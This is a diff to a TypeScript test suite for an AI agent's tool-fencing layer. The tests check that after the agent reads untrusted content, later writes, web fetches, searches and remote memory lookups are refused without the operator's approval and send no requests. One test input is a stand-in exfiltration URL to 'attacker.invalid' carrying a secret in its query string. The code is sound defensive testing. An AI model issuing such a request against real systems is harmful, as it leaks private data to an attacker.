@@ -8,6 +8,11 @@ import { fenceTools } from "./tool-fence.ts";
 import { watchTool } from "../agent/tools/watch.ts";
 import { readFileTool } from "../agent/tools/read.ts";
 import { mailTool } from "../agent/tools/mail.ts";
+import { fetchTool } from "../agent/tools/fetch.ts";
+import { searchTool } from "../agent/tools/search.ts";
+import { HindsightClient } from "../memory/hindsight.ts";
+import { memorySearchTool } from "../agent/tools/memory.ts";
+import { memoryReflectTool } from "../agent/tools/memory-reflect.ts";
 import { tmpDir } from "../testkit.ts";
 
 function execute(tools: Tools, name: string, input: unknown, toolCallId: string) {
@@ -31,9 +36,10 @@ function setup() {
 	const sources = openSources(db);
 	const effects: string[] = [];
 	const tools: Tools = {
-		fetch: defineTool({
-			description: "fetch",
+		vision: defineTool({
+			description: "local vision",
 			input: z.object({}),
+			policyContext: () => ({ destination: "local" }),
 			execute: () => ({ text: "outside" }),
 		}),
 		write_file: defineTool({
@@ -65,14 +71,111 @@ function setup() {
 	return { db, sources, effects, call };
 }
 
-test("a fetch marks the chat and a later write is refused before it runs", async () => {
+test("an untrusted read marks the chat and a later write is refused before it runs", async () => {
 	const h = setup();
 	try {
-		await h.call("fetch");
+		await h.call("vision");
 		expect(h.sources.isMarked("c")).toBe(true);
 		expect(await h.call("write_file")).toMatchObject({ error: expect.stringContaining("needs the operator's approval") });
 		expect(h.effects).toEqual([]);
 	} finally {
+		h.db.close();
+	}
+});
+
+test("fetch and search never send requests before approval exists", async () => {
+	const h = setup();
+	const originalFetch = globalThis.fetch;
+	const requests: string[] = [];
+	globalThis.fetch = Object.assign(async (input: string | URL | Request) => {
+		requests.push(typeof input === "string" ? input : input instanceof URL ? input.href : input.url);
+		return new Response(`<html><body><article>${"text ".repeat(100)}</article></body></html>`, {
+			status: 200,
+			headers: { "content-type": "text/html" },
+		});
+	}, { preconnect: globalThis.fetch.preconnect });
+	try {
+		const deps = {
+			configRef: { current: { search: [{ kind: "brave" }] } },
+			auth: { resolve: async () => undefined },
+		} as never;
+		const tools = fenceTools({
+			tools: { fetch: fetchTool(deps), search: searchTool(deps) },
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		h.sources.markConversation("c", ["outside"]);
+		for (const [name, input] of [
+			["fetch", { url: "https://attacker.invalid/?private=secret" }],
+			["search", { query: "private secret", count: 1 }],
+		] as const) {
+			expect(await execute(tools, name, input, name)).toMatchObject({
+				error: expect.stringContaining("needs the operator's approval"),
+			});
+		}
+		const cleanTools = fenceTools({
+			tools: { fetch: fetchTool(deps), search: searchTool(deps) },
+			convId: "d",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		expect(await execute(cleanTools, "fetch", { url: "https://attacker.invalid/" }, "clean-fetch"))
+			.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(await execute(cleanTools, "search", { query: "private secret", count: 1 }, "clean-search"))
+			.toMatchObject({ error: expect.stringContaining("can't be bounded") });
+		expect(requests).toEqual([]);
+	} finally {
+		globalThis.fetch = originalFetch;
+		h.db.close();
+	}
+});
+
+test("remote memory lookups do not send their query outside the local stack", async () => {
+	const h = setup();
+	const originalFetch = globalThis.fetch;
+	let requests = 0;
+	globalThis.fetch = Object.assign(async () => {
+		requests++;
+		return Response.json({});
+	}, { preconnect: globalThis.fetch.preconnect });
+	try {
+		const client = new HindsightClient({ baseUrl: "https://memory.example.com", bankId: "g" });
+		const tools = fenceTools({
+			tools: {
+				memory_search: memorySearchTool({
+					client,
+					maxTokens: 128,
+					budget: "low",
+					isExcluded: () => false,
+					noteRecall: () => {},
+				}),
+				memory_reflect: memoryReflectTool({
+					client,
+					maxTokens: 128,
+					budget: "low",
+					timeoutMs: 1000,
+					isExcluded: () => false,
+				}),
+			},
+			convId: "c",
+			epoch: 1,
+			journal: undefined,
+			checkAuthority: () => {},
+			sources: h.sources,
+		});
+		for (const name of ["memory_search", "memory_reflect"]) {
+			expect(await execute(tools, name, { query: "private operator data" }, name)).toMatchObject({
+				error: expect.stringContaining("can't be bounded"),
+			});
+		}
+		expect(requests).toBe(0);
+	} finally {
+		globalThis.fetch = originalFetch;
 		h.db.close();
 	}
 });
@@ -183,9 +286,10 @@ test("an untrusted read is withheld while a write is in flight", async () => {
 		const tools = fenceTools({
 			tools: {
 				write_file: pending,
-				fetch: defineTool({
-					description: "fetch",
+				vision: defineTool({
+					description: "local vision",
 					input: z.object({}),
+					policyContext: () => ({ destination: "local" }),
 					execute: () => ({ text: "outside" }),
 				}),
 			},
@@ -197,7 +301,7 @@ test("an untrusted read is withheld while a write is in flight", async () => {
 		});
 		const write = execute(tools, "write_file", {}, "write");
 		await Promise.resolve();
-		const read = await execute(tools, "fetch", {}, "fetch");
+		const read = await execute(tools, "vision", {}, "vision");
 		expect(read).toMatchObject({ error: expect.stringContaining("untrusted content was withheld") });
 		release();
 		await write;
